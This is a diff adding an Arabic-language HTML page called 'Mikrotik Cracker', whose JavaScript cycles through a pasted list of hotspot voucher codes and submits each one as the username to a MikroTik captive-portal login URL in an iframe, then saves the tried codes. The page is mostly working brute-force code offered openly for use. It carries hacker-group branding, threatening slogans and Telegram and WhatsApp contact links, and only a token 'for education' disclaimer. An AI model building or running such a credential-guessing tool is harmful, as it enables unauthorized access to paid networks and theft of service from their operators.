@@ -1,0 +1,245 @@
+!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8">
+  <title>𝗔𝗡𝗢𝗡𝗬𝗠𝗢𝗨𝗦 𝗬𝗘𝗠𝗘𝗡 - Mikrotik Cracker</title>
+  <style>
+    @import url('https://fonts.googleapis.com/css2?family=Fira+Code&display=swap');
+
+    body {
+      font-family: "Courier New", monospace;
+      background: #121212;
+      color: #eee;
+      padding: 10px;
+      direction: rtl;
+    }
+
+    h1 {
+      font-family: 'Fira Code', monospace;
+      color: #0f0;
+      text-align: center;
+      margin-bottom: 5px;
+      text-shadow: 0 0 5px #0f0, 0 0 10px #0f0;
+      animation: glitch 1.5s infinite;
+    }
+
+    @keyframes glitch {
+      0% { text-shadow: 0 0 5px #0f0, 0 0 10px #0f0; }
+      50% { text-shadow: 2px 0 red, -2px 0 blue; }
+      100% { text-shadow: 0 0 5px #0f0, 0 0 10px #0f0; }
+    }
+
+    pre.face {
+      background: #1a1a1a;
+      color: #6fdbb8;
+      font-size: 16px;
+      padding: 12px;
+      border-radius: 10px;
+      text-align: center;
+      user-select: none;
+      margin-bottom: 15px;
+      font-family: 'Fira Code', monospace;
+      line-height: 1.5;
+      box-shadow: inset 0 0 15px #0f0;
+    }
+
+    .warning {
+      background-color: #b33;
+      color: #fff;
+      font-weight: bold;
+      padding: 10px;
+      border-radius: 8px;
+      margin-bottom: 20px;
+      text-align: center;
+      user-select: none;
+    }
+
+    .toolsbox {
+      max-width: 640px;
+      margin: auto;
+      background: #1a1a1a;
+      padding: 18px;
+      border-radius: 10px;
+      box-shadow: 0 0 20px #0f0;
+    }
+
+    textarea,
+    input[type="text"],
+    input[type="number"] {
+      width: 100%;
+      margin-bottom: 15px;
+      padding: 10px;
+      border-radius: 6px;
+      border: none;
+      background: #2a2a2a;
+      color: #eee;
+      font-size: 16px;
+    }
+
+    button {
+      padding: 10px 20px;
+      font-weight: bold;
+      border: none;
+      border-radius: 8px;
+      background-color: #333;
+      color: #0f0;
+      cursor: pointer;
+      transition: 0.3s ease;
+      margin-bottom: 10px;
+    }
+
+    button:hover {
+      background-color: #0f0;
+      color: #000;
+    }
+
+    #dlink {
+      display: inline-block;
+      background-color: orange;
+      padding: 6px 12px;
+      border-radius: 6px;
+      color: #000;
+      text-decoration: none;
+      font-weight: bold;
+      visibility: hidden;
+      margin-top: 10px;
+    }
+
+    #currentUsername {
+      font-weight: bold;
+      font-size: 18px;
+      text-align: center;
+      color: #6fdbb8;
+      margin-bottom: 8px;
+    }
+
+    #counter {
+      text-align: center;
+      font-size: 14px;
+      margin-bottom: 12px;
+      color: #999;
+    }
+
+    iframe {
+      width: 100%;
+      height: 500px;
+      border: 2px solid #333;
+      border-radius: 8px;
+      background: #0a0a0a;
+    }
+
+    .footer-links {
+      max-width: 640px;
+      margin: 20px auto;
+      text-align: center;
+      font-size: 14px;
+    }
+
+    .footer-links a {
+      color: #f90;
+      margin: 0 15px;
+      font-weight: bold;
+      text-decoration: none;
+    }
+
+    .footer-links a:hover {
+      text-decoration: underline;
+    }
+  </style>
+</head>
+<body>
+  <h1>𝗔𝗡𝗢𝗡𝗬𝗠𝗢𝗨𝗦 𝗬𝗘𝗠𝗘𝗡 - Mikrotik Cracker</h1>
+
+  <pre class="face">
+▄︻デ══一    تم تطوير الأداة بواسطة Matrix    
+▄︻デ══一    [Matrix]    
+☠︎  لا مهرب... لا مفر... أنت التالي  ☠︎
+⚠️  الحكومه كيان... ونحن الكيان الحقيقي ⚠️
+  </pre>
+
+  <div class="warning">⚠️ تحذير: هذه الأداة لأغراض التعليم فقط. استخدامك لها هو مسؤوليتك الشخصية!</div>
+
+  <div class="toolsbox">
+    <label>ألصق قائمة البطاقات:</label>
+    <textarea id="cardsInput" placeholder="9h12345678&#10;9h87654321&#10;..."></textarea>
+
+    <label>رابط صفحة تسجيل الدخول:</label>
+    <input type="text" id="loginURL" value="http://z.net/login">
+
+    <label>الزمن بين المحاولات (ms):</label>
+    <input type="number" id="loginTimeOut" value="1000">
+
+    <button onclick="startTesting()">🚀 إبدأ التجريب</button>
+    <button onclick="stopTesting()">🛑 توقف</button>
+    <a id="dlink" href="" download="">💾 حفظ النتائج</a>
+
+    <div id="currentUsername"></div>
+    <div id="counter"></div>
+    <iframe id="loginPageViewer" src=""></iframe>
+  </div>
+
+  <div class="footer-links">
+    <a href="https://t.me/+Hvl1FMLzuZswODQ0" target="_blank">قناتي على تليجرام</a>
+    <a href="https://whatsapp.com/channel/0029VbD7kQsIXnlw96OP5A3o" target="_blank">قناة الواتساب</a>
+    <a href="https://t.me/m_a_t_r_ii_x" target="_blank">حساب التليجرام للتواصل </a>
+  </div>
+
+  <script>
+    let cardsList = [];
+    let currentIndex = 0;
+    let intervalRef = null;
+    let usedCards = [];
+
+    function startTesting() {
+      if (intervalRef) {
+        alert("🚨 التجريب جاري بالفعل!");
+        return;
+      }
+      const rawText = document.getElementById('cardsInput').value.trim();
+      if (!rawText) return alert("الرجاء لصق قائمة البطاقات أولاً.");
+
+      cardsList = rawText.split('\n').map(s => s.trim()).filter(Boolean);
+      if (cardsList.length === 0) return alert("🚫 لا توجد بطاقات صحيحة.");
+
+      currentIndex = 0;
+      usedCards = [];
+      document.getElementById('dlink').style.visibility = 'hidden';
+      intervalRef = setInterval(testNextCard, parseInt(document.getElementById('loginTimeOut').value));
+      testNextCard();
+    }
+
+    function testNextCard() {
+      if (currentIndex >= cardsList.length) {
+        stopTesting();
+        alert("✅ تم الانتهاء من تجربة كل البطاقات.");
+        return;
+      }
+
+      const card = cardsList[currentIndex];
+      usedCards.push(card);
+      document.getElementById('currentUsername').textContent = `🔍 جاري تجربة البطاقة: ${card}`;
+      document.getElementById('counter').textContent = `البطاقة ${currentIndex + 1} من ${cardsList.length}`;
+      document.getElementById('loginPageViewer').src = `${document.getElementById('loginURL').value}?username=${encodeURIComponent(card)}`;
+      currentIndex++;
+    }
+
+    function stopTesting() {
+      if (intervalRef) {
+        clearInterval(intervalRef);
+        intervalRef = null;
+        document.getElementById('currentUsername').textContent = "🛑 تم إيقاف التجريب.";
+        prepareSaveFile();
+      }
+    }
+
+    function prepareSaveFile() {
+      if (usedCards.length === 0) return;
+      const blob = new Blob([JSON.stringify(usedCards, null, 2)], { type: 'application/json' });
+      const dlink = document.getElementById('dlink');
+      dlink.href = URL.createObjectURL(blob);
+      dlink.download = "tested_cards.json";
+      dlink.style.visibility = "visible";
+    }
+  </script>
+</body>
+</html> 
